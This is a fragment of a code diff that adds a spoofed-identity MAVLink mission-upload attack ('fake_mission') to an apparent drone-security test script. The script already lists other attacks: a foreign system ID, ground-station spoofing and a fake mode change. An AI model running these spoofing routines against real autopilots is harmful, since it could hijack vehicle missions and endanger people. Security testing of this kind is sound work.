@@ -43,7 +43,15 @@ def attack_fake_setmode(m):
         time.sleep(0.3)
 
 
-ATTACKS = {"foreign_id": attack_foreign_id, "spoof_gcs": attack_spoof_gcs, "fake_setmode": attack_fake_setmode}
+def attack_fake_mission(m):
+    """A4: start a mission upload (MISSION_COUNT) with a spoofed identity."""
+    for _ in range(5):
+        m.mav.heartbeat_send(6, 8, 0, 0, 4)
+        m.mav.mission_count_send(1, 1, 2, 0)  # claim a 2-waypoint mission
+        time.sleep(0.2)
+
+
+ATTACKS = {"foreign_id": attack_foreign_id, "spoof_gcs": attack_spoof_gcs, "fake_setmode": attack_fake_setmode, "fake_mission": attack_fake_mission}
 
 if __name__ == "__main__":
     ap = argparse.ArgumentParser()
